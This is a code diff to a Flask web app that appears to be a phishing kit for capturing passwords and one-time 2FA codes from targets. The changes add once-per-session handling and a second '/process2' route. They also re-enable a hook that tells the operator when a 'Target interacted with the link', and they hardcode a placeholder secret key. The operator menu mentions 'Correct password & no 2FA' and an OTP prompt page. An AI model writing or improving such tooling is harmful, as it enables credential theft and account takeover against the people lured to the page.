@@ -76,9 +76,11 @@ import logging
 import subprocess
 from flask import Flask, request, render_template
 import threading
+from flask import session
 import time
 
 app = Flask(__name__)
+app.secret_key = "some-random-secret"
 
 
 @app.route("/", methods=["GET", "POST"])
@@ -107,7 +109,13 @@ def home():
 # choice = input("Continue? (yes/no): ").lower().strip()
 
 @app.route("/process")
+@app.route("/process2")
 def process():
+
+    if session.get("already_processed"):
+        return render_template("processing.html")
+
+    session["already_processed"] = True
 
     print("""
 [bold green][0] [bold blue]Correct password & no 2FA
@@ -153,9 +161,9 @@ def verify():
     
     return render_template("ask_otp.html")
 
-# @app.before_request
-# def user_connected():
-#     print(f"[bold red][+] [bold white]Target interacted with the link!")
+@app.before_request
+def user_connected():
+    print(f"[bold red][+] [bold white]Target interacted with the link!")
 
 if __name__ == "__main__":
     subprocess.run(["clear"])
